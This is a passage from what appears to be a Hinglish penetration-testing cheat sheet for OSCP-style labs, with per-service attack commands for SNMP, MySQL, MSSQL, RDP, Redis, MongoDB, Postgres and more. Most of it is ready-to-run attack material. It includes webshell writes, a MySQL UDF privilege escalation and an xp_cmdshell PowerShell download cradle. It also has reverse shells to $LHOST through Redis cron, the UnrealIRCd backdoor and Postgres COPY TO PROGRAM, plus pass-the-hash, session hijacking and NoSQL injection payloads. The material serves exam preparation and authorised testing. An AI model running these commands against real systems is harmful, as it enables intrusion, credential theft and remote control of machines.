+# Process command lines (aur behtar — args me passwords dikh sakte hain!):
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.4.2.1.5
+# Installed software:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.6.3.1.2
+# Network interfaces:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.2.2.1
+# Khule TCP ports:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.6.13.1.3
+# User accounts:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.4.1.77.1.2.25
+# System info:
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.1
+
+# ── SNMP-CHECK ──
+snmp-check $IP -c "$COMMUNITY" -v 1   # stock Kali par NAHI hai — agar "command not found" aaye to iske bajaye snmpwalk 1.3.6.1.2.1.1 (upar) use karo
+snmp-check $IP -c "$COMMUNITY" -v 2c
+
+# ── SNMPSET (write, agar community writable ho) ──
+snmpset -c private -v1 $IP 1.3.6.1.2.1.1.6.0 s "pwned"
+
+# ── SNMP SE SHELL (agar Net-SNMP me extend ho) ──
+# Agar extend functionality enabled hai:
+snmpwalk -c "$COMMUNITY" -v2c $IP NET-SNMP-EXTEND-MIB::nsExtendOutputFull
+
+# ── TIPS ──
+# Process args aksar leak karte hain: passwords, connection strings, API keys
+# Windows SNMP usernames, shares, services, software list leak karta hai
+# SNMPv3 auth — mile hue SNMPv3 user/credentials se badlo (pehle dhoondho: snmpwalk -v3 -l noAuthNoPriv -u &lt;user&gt; $IP):
+snmpwalk -v3 -l authPriv -u $SNMP_USER -a SHA -A $SNMP_AUTH -x AES -X $SNMP_PRIV $IP
+</code></pre>
+</details>
+<details id="ref-4-11-mysql-port-3306">
+<summary>🗄️ 4.11 MySQL --- Port 3306</summary>
+<p><code>[PORT:3306] [SERVICE:MYSQL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+mysql -h $IP -u root -p
+mysql -h $IP -u root --password=''
+mysql -h $IP -u root --password=root
+mysql -h $IP -u '' --password=''     # Anonymous
+
+# ── ENUMERATION ──
+SHOW databases;
+USE mysql;
+SHOW tables;
+SELECT * FROM user;                  # Username + password hashes
+SELECT user, host, authentication_string FROM mysql.user;
+SELECT @@hostname, @@datadir, @@version, @@global.secure_file_priv;
+SHOW variables LIKE 'secure_file_priv';  # Khaali = koi directory restriction nahi; phir bhi FILE privilege (SHOW GRANTS) + writable path chahiye
+
+# ── FILE PADHO ──
+SELECT LOAD_FILE('/etc/passwd');
+SELECT LOAD_FILE('/root/.ssh/id_rsa');
+SELECT LOAD_FILE('/var/www/html/config.php');
+
+# ── FILE LIKHO → WEBSHELL ──
+SELECT "&lt;?php system($_GET['cmd']); ?&gt;" INTO OUTFILE '/var/www/html/shell.php';
+SELECT "&lt;?php system($_GET['cmd']); ?&gt;" INTO DUMPFILE '/var/www/html/shell.php';
+-- Chahiye: FILE privilege + secure_file_priv = '' + path par write access
+
+# ── UDF PRIVILEGE ESCALATION ──
+# .so pehle STAGE karo — agar /tmp/raptor_udf2.so kabhi transfer hi nahi hua to neeche wala block NULL se fail hoga:
+#   1) Kali par: searchsploit -m &lt;raptor_udf2.c EDB id&gt; &amp;&amp; gcc -shared -o raptor_udf2.so raptor_udf2.c -fPIC
+#   2) raptor_udf2.so target par /tmp/ me transfer karo (§15 transfer methods dekho).
+#   3) Pehle plugin_dir check karo, aur ki wo writable hai:
+SELECT @@global.plugin_dir;   # PEHLE chalao — /usr/lib/mysql/plugin (Debian), /usr/lib64/mysql/plugin (RHEL), /usr/lib/mariadb/plugin (MariaDB)
+# Agar root ki tarah chal raha hai + plugin_dir writable hai:
+use mysql;
+create table foo(line blob);
+insert into foo values(load_file('/tmp/raptor_udf2.so'));
+select * from foo into dumpfile '&lt;plugin_dir-from-above&gt;/raptor_udf2.so';
+create function do_system returns integer soname 'raptor_udf2.so';
+select do_system('id &gt; /tmp/out; chown user /tmp/out');
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+# Scope + lockout policy pakki karo; sirf chhoti, evidence se bani shortlist use karo.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l root -P "$SHORTLIST" $IP mysql -t 2
+
+# ── NMAP SCRIPTS ──
+nmap --script mysql-info,mysql-databases,mysql-users,mysql-empty-password -p3306 $IP
+</code></pre>
+</details>
+<details id="ref-4-12-mssql-port-1433">
+<summary>🗄️ 4.12 MSSQL --- Port 1433</summary>
+<p><code>[PORT:1433] [SERVICE:MSSQL]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+impacket-mssqlclient domain/user@$IP
+impacket-mssqlclient user@$IP -windows-auth     # Windows auth
+impacket-mssqlclient user@$IP -port 1433
+
+# ── ENUMERATION ──
+SELECT @@version;
+SELECT name FROM sys.databases;
+SELECT name FROM sys.tables;
+SELECT name FROM master.dbo.sysdatabases;
+SELECT srvname, isremote FROM sysservers;     # Linked servers!
+SELECT * FROM fn_my_permissions(NULL, 'SERVER');
+EXEC xp_msver;                                # Server info
+
+# ── XP_CMDSHELL → RCE ──
+-- Enable karo (sysadmin chahiye):
+EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
+EXEC xp_cmdshell 'whoami';
+# Pre-flight: echo $LHOST — neeche wale URL me tumhari asli Kali IP honi chahiye, literal shabd LHOST nahi.
+EXEC xp_cmdshell 'powershell -c "IEX(New-Object Net.WebClient).DownloadString(''http://$LHOST/shell.ps1'')"';
+
+-- Agar seedha enable na ho:
+EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;
+DECLARE @shell INT;
+EXEC sp_OACreate 'WScript.Shell', @shell OUTPUT;
+EXEC sp_OAMethod @shell, 'Run', NULL, 'cmd /c whoami &gt; C:\output.txt', 0, TRUE;
+
+# ── LINKED SERVER ATTACK ──
+EXEC ('SELECT @@version') AT [&lt;srvname-from-sysservers&gt;];   # upar sysservers query ke asli srvname se badlo — [linkedserver] koi naam nahi hai
+EXEC ('EXEC xp_cmdshell ''whoami''') AT [&lt;srvname-from-sysservers&gt;];
+
+# ── FILE PADHO ──
+CREATE TABLE t (content NVARCHAR(4000));
+BULK INSERT t FROM 'c:\windows\win.ini' WITH (ROWTERMINATOR = '\n');
+SELECT * FROM t;
+
+# Forced-authentication / poisoning workflow jaan-bujh kar chhoda gaya hai.
+
+# ── NMAP + CME ──
+nmap --script ms-sql-info,ms-sql-config,ms-sql-empty-password -p1433 $IP
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -q "SELECT @@version"
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth -q "EXEC xp_cmdshell 'whoami'"
+</code></pre>
+</details>
+<details id="ref-4-13-rdp-port-3389">
+<summary>🖥️ 4.13 RDP --- Port 3389</summary>
+<p><code>[PORT:3389] [SERVICE:RDP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap --script rdp-enum-encryption,rdp-vuln-ms12-020 $IP -p3389
+nmap --script rdp-enum-encryption -p3389 $IP
+
+# ── CONNECT ──
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP +clipboard              # Clipboard enable karo
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP /drive:kali,/tmp        # /tmp ko share ki tarah mount karo
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP /dynamic-resolution /cert-ignore
+xfreerdp /u:Administrator /pth:NTLMHASH /v:$IP          # Pass-the-hash!
+rdesktop -u "$AUTH_USER" $IP -g 1280x720   # sirf legacy fallback — pehle xfreerdp try karo
+rdesktop -u "$AUTH_USER" $IP -r disk:share=/tmp         # Share mount karo
+
+# ── PASS-THE-HASH RDP ──
+# Chahiye: target par Restricted Admin Mode enabled
+# STATE CHANGE: pehle maujooda value record karo aur rollback command likho.
+reg query "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin
+# Sirf tab enable karo jab pakka raasta use maange aur tumhare paas local admin ho:
+reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f
+xfreerdp /u:Administrator /pth:NTLMHASH /v:$IP
+
+# ── CVEs ──
+# BlueKeep (CVE-2019-0708) - Pre-auth RCE - Windows 7/2008R2/2003/XP
+# PEHLE PATCH CHECK: exploit chhoone se pehle pakka karo target asal me unpatched hai (build / installed updates
+# MSRC CVE-2019-0708 ke khilaf) — patched host ek-target MSF lock aur koshish
+# dono barbaad karta hai. Akele nmap check exploitability saabit nahi karta.
+# Sahi BlueKeep check: target build / installed updates ko MSRC CVE-2019-0708
+# fixed builds se milao (nmap rdp-vuln-ms12-020 MS12-020/CVE-2012-0002 check karta hai,
+# ek ALAG vulnerability — ye BlueKeep patch status ke baare me kuch nahi kehta).
+#   nmap -sV -p3389 $IP   # exact build record karo, phir use MSRC fixed-build list se check karo
+# WARNING — UNSTABLE: BlueKeep target ko BSOD / crash kar sakta hai. Bina snapshot (lab)
+# ya doosra shell / doosra raasta pehle bank kiye, aur upar wale patch check ke baad hi chalao.
+# Crash hua target machine ki keemat le sakta hai.
+# MSF EK-TARGET LOCK — sirf ye target chunne ke baad: use exploit/windows/rdp/cve_2019_0708_bluekeep_rce
+# DejaBlue (CVE-2019-1181/1182) - Windows 7 SP1/2008R2/2012/2012R2/8.1/10; 13 Aug 2019 ko published; dono CVSS 9.8; Aug 2019 rollups me fix. BlueKeep wali hi RDP RCE family — wahi patch-check + BSOD niyam lagte hain.
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+# Scope + lockout policy pakki karo; sirf chhoti, evidence se bani shortlist use karo.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l administrator -P "$SHORTLIST" rdp://$IP -t 1 -f
+test -s "$SHORTLIST" &amp;&amp; crowbar -b rdp -s $IP/32 -u user -C "$SHORTLIST" -n 1
+
+# ── SCREENSHOT LENA (agar RDP session zinda hai lekin locked hai) ──
+# Agar code exec hai lekin interactive nahi:
+# Sessions PEHLE list karo — session 1 aksar galat session hota hai (ya hota hi nahi):
+query user
+qwinsta
+tscon &lt;ID&gt; /dest:console   # Doosre user ka session hijack karo — upar wali asli ID use karo, hardcoded 1 nahi!
+</code></pre>
+</details>
+<details id="ref-4-14-winrm-ports-5985-5986">
+<summary>🔧 4.14 WinRM --- Ports 5985, 5986</summary>
+<p><code>[PORT:5985] [PORT:5986] [SERVICE:WINRM]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CHECK KARO PAHUNCH SAKTE HO YA NAHI ──
+nmap -p5985,5986 $IP
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+
+# ── EVIL-WINRM (sabse achha tool) ──
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+evil-winrm -i $IP -u user -H NTLMHASH          # PtH
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" -S            # SSL (port 5986)
+# -e binaries upload/exec karta hai, -s PS1 scripts load karta hai — har flag apni line par, backslash ke baad koi trailing comment nahi:
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" \
+  -e /path/to/executables \
+  -s /path/to/ps1-scripts
+
+# evil-winrm ke andar:
+# upload /local/file C:\remote\file
+# download C:\remote\file /local/file
+# Invoke-Binary /path/to/binary   (AV bypass)
+# menu    → available commands dikhata hai
+
+# ── SSL WINRM (5986) ──
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" -S   # -S default 5986 hai — -P 5986 mat jodo
+# Ya cert ke saath:
+evil-winrm -i $IP -c cert.pem -k key.pem -S
+</code></pre>
+</details>
+<details id="ref-4-15-redis-port-6379">
+<summary>! 4.15 Redis --- Port 6379</summary>
+<p><code>[PORT:6379] [SERVICE:REDIS]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── BINA LOGIN ACCESS ──
+# Reference PoC (redis-rce, command nahi hai): https://github.com/Ridter/redis-rce/pull/5
+redis-cli -h $IP ping          # PONG = pahunch sakte ho
+redis-cli -h $IP
+&gt; info server                   # Version + OS
+&gt; config get *                  # Saari config settings — auth chahiye; agar ping NOAUTH de to pehle AUTH block chalao
+&gt; SCAN 0                        # Keys list karo — KEYS * kabhi nahi (badi DB block kar deta hai)
+&gt; get key_name                  # Key ki value nikalo
+&gt; dbsize                        # Keys ki ginti
+
+# ── AUTH KE SAATH ──
+# -a mat use karo (Redis 6+ me deprecated hai, har call par warn karta hai, aur password ps/history me leak karta hai):
+# Connect karo, phir shell ke andar AUTH karo (agli lines dekho).
+redis-cli -h $IP
+&gt; AUTH password
+
+# ── REDIS SE WEBSHELL ──
+redis-cli -h $IP
+&gt; config set dir /var/www/html
+&gt; config set dbfilename shell.php
+&gt; set pwn "&lt;?php system($_GET['cmd']); ?&gt;"
+&gt; save
+# → Access: http://$IP/shell.php?cmd=id
+
+# ── REDIS SE SSH KEY ──
+ssh-keygen -t rsa -f /tmp/redis_key -N ""
+(echo -e "\n\n"; cat /tmp/redis_key.pub; echo -e "\n\n") &gt; /tmp/spaced.txt
+# MUTATION GATE: CONFIG GET dir/dbfilename record karo aur destination pehle bacha kar rakho.
+redis-cli -h $IP config get dir
+redis-cli -h $IP config get dbfilename
+redis-cli -h $IP -x set pwn &lt; /tmp/spaced.txt
+redis-cli -h $IP config set dir /root/.ssh/
+redis-cli -h $IP config set dbfilename authorized_keys
+redis-cli -h $IP save
+ssh -i /tmp/redis_key root@$IP
+
+# ── REDIS CRON JOB RCE — TABAAHI WALA AAKHRI RAASTA ──
+# Ye privileged crontab overwrite kar sakta hai. Pehle backup lo aur rollback likho.
+# PEHLE BACKUP (section ki apni warning, kaam layak banayi hui): maujooda config record karo aur
+# overwrite karne se pehle maujooda crontab copy karo — rollback hai: config set dir/dbfilename
+# record ki values par wapas, copy ki file restore karo, phir save karo.
+redis-cli -h $IP config get dir
+redis-cli -h $IP config get dbfilename
+# cp /var/spool/cron/crontabs/root /tmp/root.cron.bak   # target par, agar file hai to
+redis-cli -h $IP config set dir /var/spool/cron/crontabs/
+redis-cli -h $IP config set dbfilename root
+redis-cli -h $IP set pwn "\n\n* * * * * bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1\n\n"
+redis-cli -h $IP save
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -P "$SHORTLIST" redis://$IP -t 1 -f
+</code></pre>
+</details>
+<details id="ref-4-16-oracle-tns-port-1521">
+<summary>🔶 4.16 Oracle TNS --- Port 1521</summary>
+<p><code>[PORT:1521] [SERVICE:ORACLE]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── PEHLE LISTENER / VERSION ──
+nmap --script oracle-tns-version -p1521 $IP
+tnscmd10g version -h $IP
+tnscmd10g status -h $IP
+
+# ── SERVICE NAAM / SID ──
+# App config, errors, files ya listener output se mile naam behtar hain.
+# Agar phir bhi na pata ho to EK focused discovery method use karo aur candidate milte hi ruko:
+odat sidguesser -s $IP -p 1521
+
+# ── AUTH — PASSWORD COMMAND LINE SE BAHAR RAKHO ──
+# SQL*Plus password poochta hai. SID/SERVICE sirf discovery ke baad badlo.
+# sqlplus (Oracle Instant Client) Kali ke saath NAHI aata aur Kali repos me nahi hai —
+# exam se pehle Oracle ki site se install karo. Iske bina odat-only raasta use karo (upar odat sidguesser / modules).
+sqlplus -L user@//$IP:1521/&lt;SID-from-sidguesser&gt;   # SID upar odat sidguesser step se hai — literal SID ORA-12505 se fail hota hai
+
+# ── AUTH KE BAAD ──
+# User/roles/version record karo, phir evidence se supported EK exact ODAT/SQL raasta chuno.
+# Default me `odat all` MAT chalao. Badi password guessing shuru MAT karo.
+# Exact module se pehle installed syntax check karo:
+odat --help
+
+# Faisle ka raasta:
+# listener/version → SID/service → sahi wajah wala credential → DB role/privileges
+# → exact prerequisite wala module sirf tab jab wo target ko aage badhaye
+</code></pre>
+</details>
+<details id="ref-4-17-mongodb-port-27017">
+<summary>🍃 4.17 MongoDB --- Port 27017</summary>
+<p><code>[PORT:27017] [SERVICE:MONGODB]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+# Legacy `mongo` shell MongoDB 6.0 me hata diya gaya aur maujooda Kali par nahi hai — mongosh use karo:
+mongosh "mongodb://$IP:27017/admin" -u "$AUTH_USER" -p   # password prompt
+mongosh "mongodb://$IP:27017/" 
+
+# ── ENUMERATION ──
+&gt; show dbs
+&gt; use admin
+&gt; db.getUsers()
+&gt; db.runCommand({connectionStatus:1})
+&gt; db.adminCommand({listDatabases:1})
+&gt; show collections
+&gt; db.&lt;collection-from-show-collections&gt;.find().pretty()   # "collection" ko upar show collections ke asli naam se badlo
+
+# ── NOSQL INJECTION ──
+# MongoDB backend use karne wale web forms me:
+username[$ne]=invalid&amp;password[$ne]=invalid   # Not-equal wala bypass
+username=admin&amp;password[$regex]=.*            # Regex bypass
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+# Mongo Injection ke payloads:
+username=admin'%20||%20'1'=='1'&amp;password=x
+</code></pre>
+</details>
+<details id="ref-4-18-vnc-ports-5900-5909">
+<summary>🖥️ 4.18 VNC --- Ports 5900-5909</summary>
+<p><code>[PORT:5900] [SERVICE:VNC]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap -sV -p5900 $IP
+nmap -Pn -n --script vnc-info -p5900 $IP
+
+# ── CONNECT ──
+vncviewer $IP
+vncviewer $IP:1           # Display 1
+vncviewer $IP::5901       # Saaf port
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+# Scope + lockout policy pakki karo; sirf chhoti, evidence se bani shortlist use karo.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -P "$SHORTLIST" $IP vnc -t 1
+test -s "$SHORTLIST" &amp;&amp; medusa -h $IP -P "$SHORTLIST" -M vnc -t 1
+
+# ── SAVE KIYA VNC PASSWORD DECRYPT KARO ──
+# Mila .vnc config ya registry entry
+# Decrypt karo (fixed 3DES key use hoti hai):
+python3 -c "
+import base64; from Crypto.Cipher import DES3
+enc = bytes.fromhex('HEXPASSWORD')   # VNC password = 8 bytes = 16 hex chars — agar tumhara hex lamba hai to pehle 16 chars lo
+key = b'\xe8\x4a\xd6\x60\xc4\x72\x1a\xe0'
+print(DES3.new(key, DES3.MODE_ECB).decrypt(enc).rstrip(b'\x00'))"
+# Ya use karo: vncpwd / vncpasswd tool
+</code></pre>
+</details>
+<details id="ref-4-19-other-notable-services">
+<summary>📞 4.19 Dusri Khaas Services</summary>
+<p><code>[SERVICE:UNKNOWN] [SERVICE:4.19]</code> — unknown service: banner → TLS cert → manual protocol pehchan (C1 dekho).</p>
+<pre class="ref-code"><code class="language-bash"># ── TELNET (23) ──
+telnet $IP 23
+# Sirf sahi wajah wala default/jaana credential haath se test karo; default me spray mat karo.
+nmap -Pn -n -sV --script telnet-encryption -p23 $IP
+
+# ── POP3 (110) ──
+nc -nv $IP 110
+USER admin
+PASS &lt;password&gt;   # mile hue/default password ($AUTH_PASS) se badlo — literal shabd "password" password nahi hai
+LIST           # Emails list karo
+RETR 1         # Email 1 padho
+
+# ── IMAP (143) ──
+nc -nv $IP 143
+a LOGIN &lt;user&gt; &lt;password&gt;   # dono badlo — $AUTH_USER / $AUTH_PASS
+a LIST "" "*"
+a SELECT INBOX
+a FETCH 1 BODY[]
+
+# ── IRC (6667) ──
+nmap --script irc-botnet-channels,irc-info -p6667 $IP
+# UnrealIRCd backdoor (CVE-2010-2075) — sirf UnrealIRCd 3.2.8.1 (backdoored release); 12 Jun 2010 ko disclosed, CVSS 7.5; pehle 6667 banner me version check karo
+nc -nv $IP 6667
+AB; bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1
+
+# ── RSYNC (873) ──
+rsync rsync://$IP/                    # Modules list karo
+rsync rsync://$IP/share               # Share ka content list karo
+# SIRF jab ek exact artifact target compromise karne ke liye zaroori ho:
+# rsync rsync://$IP/share/path/NECESSARY_FILE loot/necessary/
+echo 'test' &gt; /tmp/rsync-test.txt   # pehle local file banao
+rsync /tmp/rsync-test.txt "rsync://$IP/&lt;module-from-list-above&gt;/"  # rsync rsync://$IP/ se asli module naam — "share" placeholder hai; module writable saabit hone ke baad hi upload karo
+# Module ko Kali par recursively mirror mat karo; objective ke baad zaroori local copy delete kar do.
+
+# ── CUPS (631) ──
+curl http://$IP:631/
+nmap --script cups-info -p631 $IP
+
+# ── DOCKER API (2375, 2376) ──
+curl http://$IP:2375/version
+curl http://$IP:2375/containers/json
+docker -H tcp://$IP:2375 ps
+docker -H tcp://$IP:2375 run -v /:/mnt -it alpine chroot /mnt sh
+curl -k https://$IP:2376/version   # TLS API — 2376 par plain HTTP kuch nahi deta
+docker -H tcp://$IP:2376 --tlsverify ps   # client certs chahiye; unke bina upar wala curl hi check hai
+
+# ── KUBERNETES API (6443, 8443, 8080) ──
+curl https://$IP:6443/api/v1 -k
+kubectl --server=https://$IP:6443 --insecure-skip-tls-verify=true get pods --all-namespaces   # skip-TLS-verify sirf lab/exam probe hai, production aadat nahi
+# kubectl stock Kali par NAHI hai — curl fallback (install zaroori nahi): curl -k https://$IP:6443/api/v1/namespaces/default/pods
+
+# ── ELASTICSEARCH (9200) ──
+curl http://$IP:9200/
+curl http://$IP:9200/_cat/indices
+curl http://$IP:9200/&lt;index-from-_cat_indices&gt;/_search?pretty   # "index" asli index nahi hai — upar _cat/indices line se ek use karo
+
+# ── CASSANDRA (9042) ──
+nmap --script cassandra-info -p9042 $IP
+
+# ── POSTGRES (5432) ──
+# psql password poochta hai (prompt force karne ke liye -W use karo):
+psql -h $IP -U postgres
+psql -h $IP -U postgres -c "\l"      # Databases list karo
+psql -h $IP -U postgres -c "SELECT pg_read_file('/etc/passwd')"
+# COPY TO PROGRAM ko SUPERUSER login chahiye — pehle check karo (psql password poochta hai; -W prompt force karta hai):
+psql -h $IP -U postgres -W -c "SELECT usesuper FROM pg_user WHERE usename = current_user;"
+# Neeche COPY lines SIRF tab chalao jab usesuper true ho.
+psql -h $IP -U postgres -c "COPY (SELECT '') TO PROGRAM 'id'"
+# COPY TO PROGRAM se RCE:
+psql -h $IP -U postgres -c "COPY (SELECT '') TO PROGRAM 'bash -c ''bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1'''"
+
+# ── KERBEROS (88) ──
+# Poore Kerb attacks ke liye Active Directory section dekho
+nmap --script krb5-enum-users --script-args krb5-enum-users.realm=domain.com -p88 $IP
+# Chhoti evidence wali list behtar hai; default me mega-list enumeration se bacho.
+kerbrute userenum -d domain.com users.txt --dc $IP -o valid_users.txt
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-5-vulnerability-identification">5. VULNERABILITY PEHCHANNA</h2>
+<details id="ref-5-1-searchsploit-master-workflow">
+<summary>🔎 5.1 Searchsploit --- Master Workflow</summary>
+<pre class="ref-code"><code class="language-bash"># ── BASIC SEARCH ──
+searchsploit apache 2.4.49
+searchsploit openssh 7.2
+searchsploit "windows 7" "privilege escalation"
+searchsploit -t "Remote" "Buffer Overflow"    # Title se search
+
+# ── FLAGS ──
+searchsploit -x 12345          # Examine karo (bina copy kiye padho)
+searchsploit -m 12345          # Mirror karo (maujooda dir me copy)
+searchsploit -w 12345          # Web URL dikhao
+searchsploit --update          # Database update karo
+searchsploit -p 12345          # Poora path
+
+# ── NMAP OUTPUT SE SEARCH ──
+test -f scans/nmap/tcp-detail.xml &amp;&amp; searchsploit --nmap scans/nmap/tcp-detail.xml || echo "run §3.1 STEP 2 first"
+
+# ── EXPLOITS THEEK KARO (aam dikkat) ──
+# Exploit me LHOST/LPORT/RHOST badlo:
+sed -i "s/LHOST/${LHOST}/g" exploit.py
+# Python2 → Python3:
+# 2to3 maujooda Kali (Python 3.13) par hata diya gaya hai — try karo: python3 -m lib2to3 exploit.py -w   # warna print()/urllib imports haath se theek karo
+# Imports check karo, urllib dikkat theek karo:
+# Py3 me urllib ke bajaye urllib.request, urllib.parse
+
+# ── C EXPLOITS COMPILE KARO ──
+gcc exploit.c -o exploit
+gcc exploit.c -o exploit -m32                          # 32-bit
+gcc exploit.c -o exploit -pthread -lcrypt              # Libs ke saath
+gcc exploit.c -o exploit -lpthread                     # Pthread
+# Windows ke liye cross-compile karo:
+i686-w64-mingw32-gcc exploit.c -o exploit.exe          # 32-bit Windows
+x86_64-w64-mingw32-gcc exploit.c -o exploit64.exe      # 64-bit Windows
+i686-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32 # Winsock ke saath
+
+# ── EXPLOIT BADALNE KI CHECKLIST ──
+# KOI BHI exploit chalane se pehle:
+# 1. Code padho — samjho wo karta kya hai
+# 2. Check karo: listener chahiye? kaun sa port?
+# 3. IP, port, path variables update karo
+# 4. Python version ki zaroorat check karo
+# 5. Library dependencies check karo (pip install X)
+# 6. Ho sake to local machine par test karo
+# 7. Koi tabaahi wala operation note karo (rm, format, crash)
+</code></pre>
+</details>
+<details id="ref-5-2-metasploit-smart-usage-for-oscp">
+<summary>🎯 5.2 Metasploit --- OSCP Ke Liye Samajhdari Se Use</summary>
+<blockquote>
+<p>⚠️ <strong>EXAM-RESTRICTED</strong> · <code>[REQ:ONE_SELECTED_TARGET]</code> · <code>check</code> selected target ko pakka kar deta hai · Metasploit ko pivoting ke liye kabhi use mat karo.</p>
+</blockquote>
+<pre class="ref-code"><code class="language-bash"># ── SETUP ──
+msfconsole -q                          # Chup-chaap shuru karo
+msf&gt; workspace -a $IP
+msf&gt; db_import scans/nmap/tcp-detail.xml  # MSF target chunne ke baad save kiya Nmap XML import karo (§3.1 STEP 2 tcp-detail.xml banata hai)
+
+# ── SEARCH ──
+msf&gt; search type:exploit platform:windows ms17-010
+msf&gt; search cve:2021-41773
+msf&gt; search name:eternalblue
+
+# ── BINA METERPRETER USE KARO (OSCP ke liye — shell payloads use karo!) ──
+msf&gt; use exploit/windows/smb/ms17_010_eternalblue
+msf&gt; set PAYLOAD windows/shell_reverse_tcp   # Meterpreter NAHI
+msf&gt; set RHOSTS $IP
+msf&gt; set LHOST $LHOST
+msf&gt; set LPORT $LPORT
+msf&gt; run
+
+# ── AUXILIARY MODULES — YE *BHI* EK-TARGET LIMIT ME GINTE HAIN ──
+msf&gt; use auxiliary/scanner/smb/smb_ms17_010   # Sirf scanning
+msf&gt; use auxiliary/scanner/ssh/ssh_enumusers
+msf&gt; use auxiliary/scanner/mssql/mssql_login
+
+# dikkat suljhana
+# agar msf "ambiguous" kahe (module naam kai se match karta hai): poora path use karo, jaise use exploit/windows/smb/ms17_010_eternalblue — reload karo: msf&gt; reload_all   # (_reload_all_ nahi)
+# agar _run_ command chalane ke baad unable to load package aa raha hai to root shell me _msfdb reinit_ try karo
+
+# ── TIPS ──
+# PAYLOAD JALDI NIYAM: msfvenom -p PAYLOAD chunta hai (apne aap Meterpreter nahi). Normal Windows command shells ke liye windows/shell_reverse_tcp behtar hai.
+# windows/shell_reverse_tcp = BEHTAR normal stageless Windows command shell; default me use karo.
+# windows/x64/meterpreter/reverse_tcp = staged Meterpreter, SIRF EK chuna target.
+# Exact handler PAYLOAD ko msfvenom -p se milao aur LHOST/LPORT milao.
+# run -j handler ko background karta hai; ExitOnSession false LISTENER ko zinda rakhta hai, session ko nahi.
+# Upar exam rules reference me "msfvenom -p, normal shell vs Meterpreter" dekho.
+# OSCP NIYAM: Auxiliary/Exploit/Post modules aur Meterpreter EK target tak seemit hain.
+# Kisi target par module ka `check` use karna bhi Metasploit use ko usi target par lock kar deta hai.
+# Metasploit pivoting ke liye use nahi ho sakta.
+# msfvenom aur exploit/multi/handler saare targets ke khilaf use ho sakte hain;
+# Meterpreter payload use ab bhi ek chune target tak seemit hai.
+# Doosre targets scan karne ke liye Nmap/haath ke tools use karo aur record karo kaun sa target MSF-locked hai.
+</code></pre>
+</details>
+<hr/>
+<details id="ref-5-x-2026-cve-triage-methodology-do-not-exploit-by-version-alone">
+<summary>➜ 5.x 2026 CVE Triage Methodology --- Sirf Version Dekh Kar Exploit Mat Karo</summary>
+<pre class="ref-code"><code class="language-text">EXACT PRODUCT
+      ↓
+EXACT VERSION / BUILD / PACKAGE REVISION
+      ↓
+VENDOR ADVISORY
+      ↓
+NVD / SECURITY TRACKER
+      ↓
+LOCAL YA REMOTE?
+      ↓
+AUTHENTICATION / PRIVILEGE CHAHIYE?
+      ↓
+CONFIGURATION / MODULE / DRIVER KI ZAROORI SHARTEIN
+      ↓
+MITIGATIONS / PATCH BACKPORTS
+      ↓
+PUBLIC PoC / REPRODUCER
+      ↓
+SOURCE + PREREQUISITE KI JAANCH
+      ↓
+TARGET
+</code></pre>
+<p>Pakka LOCAL/REMOTE gate: <strong>03 §5.1 me CVE Context Card</strong> hi ek pakka card hai — version par aadharit exploit ko gambheer time dene se pehle use bharo. Ye section triage workflow hai; card har CVE ka record hai.</p>
+<p>Har candidate CVE ke liye record karo:</p>
+<ul>
+<li>[ ] CVE ID</li>
+<li>[ ] Product/component</li>
+<li>[ ] Asar wale versions/builds</li>
+<li>[ ] Local/remote/authenticated</li>
+<li>[ ] Zaroori privileges</li>
+<li>[ ] Zaroori configuration/module/service</li>
+<li>[ ] Architecture</li>
+<li>[ ] Mitigations</li>
